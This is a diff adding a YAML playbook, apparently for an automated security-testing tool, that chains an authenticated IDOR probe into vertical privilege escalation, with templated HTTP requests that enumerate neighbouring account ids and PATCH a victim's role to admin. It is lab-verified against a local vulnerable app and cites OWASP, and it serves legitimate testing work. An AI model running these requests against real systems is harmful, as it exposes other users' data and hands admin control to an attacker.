@@ -1,0 +1,141 @@
+schema_version: "1.0.0"
+id: auth-admin-pivot
+title: "Authenticated IDOR → horizontal/vertical privilege escalation"
+summary: >
+  Starting from a low-privilege authenticated session, probe object references for
+  IDOR, pivot horizontally to another user, then attempt vertical escalation to an
+  admin-scoped action. Demonstrates stateful session reuse and cross-step dataflow.
+category: web-appsec
+tags: [access-control, idor, privilege-escalation, auth]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: Applies to an authenticated app exposing numeric/guessable object references.
+  required_signals:
+    - auth.session.established
+    - api.object_reference.sequential
+    - access_control.object_level.unverified
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: low_priv_creds
+    type: dictionary
+    external: true
+    description: Credentials for a normal, low-privilege account (test account).
+  - name: session_cookie
+    type: token
+    description: Session established for the low-privilege user.
+  - name: self_id
+    type: integer
+    description: The low-priv user's own object id.
+  - name: victim_id
+    type: integer
+    description: Another user's object id reached via IDOR.
+
+workflow_start: establish-session
+steps:
+  - id: establish-session
+    intent: Log in as the low-privilege user and open a reusable session.
+    impact: read_only
+    consumes: [low_priv_creds]
+    session:
+      opens: user-session
+    captures:
+      - name: session_cookie
+        from: response.header.set-cookie
+      - name: self_id
+        from: response.body.user.id
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "set-cookie"
+        confidence: high
+    pivots:
+      on_success: [probe-idor]
+
+  - id: probe-idor
+    intent: Request a resource bound to self_id, then increment/decrement to reach other ids.
+    impact: read_only
+    session:
+      continues: user-session
+    consumes: [self_id, session_cookie]
+    payloads:
+      - "GET {{TARGET_URL}}/api/accounts/{{self_id}}   (baseline)"
+      - "GET {{TARGET_URL}}/api/accounts/{{self_id}}±N  (probe neighbours)"
+    captures:
+      - name: victim_id
+        from: derived
+        description: An id that returns another user's data with HTTP 200.
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "a different user's PII in the response body"
+        confidence: high
+        note: 403/404 on neighbours means object-level access control is enforced.
+    pivots:
+      on_success: [escalate-vertical]
+      on_failure: [done-negative]
+
+  - id: escalate-vertical
+    intent: >
+      Attempt a privileged action while still on the low-priv session — e.g. set
+      role=admin on victim_id, or call an admin-only endpoint with the user cookie.
+    impact: state_changing
+    session:
+      continues: user-session
+    consumes: [victim_id, session_cookie]
+    payloads:
+      - "PATCH {{TARGET_URL}}/api/accounts/{{victim_id}}  {\"role\":\"admin\"}"
+      - "POST {{TARGET_URL}}/admin/actions  Cookie: {{session_cookie}}"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "role.*admin|action accepted"
+        confidence: high
+    pivots:
+      on_success: [verify-admin]
+      on_failure: [done-idor-only]
+
+  - id: verify-admin
+    intent: Confirm admin capability independently (read an admin-only resource).
+    impact: read_only
+    session:
+      continues: user-session
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "admin dashboard|all users"
+        confidence: high
+    pivots:
+      on_completion: [done-positive]
+    notes: >
+      KNOWN SCHEMA GAP (report to W2): the natural next move is to hand off to the
+      `jwt-alg-none` playbook once admin is reached. v1 pivots can only target steps
+      within THIS playbook — there is no cross-playbook pivot edge yet.
+
+  - id: done-positive
+    intent: Terminal — vertical escalation to admin confirmed.
+    impact: read_only
+
+  - id: done-idor-only
+    intent: Terminal — IDOR confirmed (horizontal) but no vertical escalation.
+    impact: read_only
+
+  - id: done-negative
+    intent: Terminal — object-level access control enforced; no IDOR.
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: "local: express app, sequential account ids, missing object-level authz"
+  date: "2026-12-05"
+  source: "https://owasp.org/API-Security/editions/2023/en/0xa1-broken-object-level-authorization/"
+
+references:
+  - "OWASP API1:2023 Broken Object Level Authorization"
+  - "OWASP API5:2023 Broken Function Level Authorization"
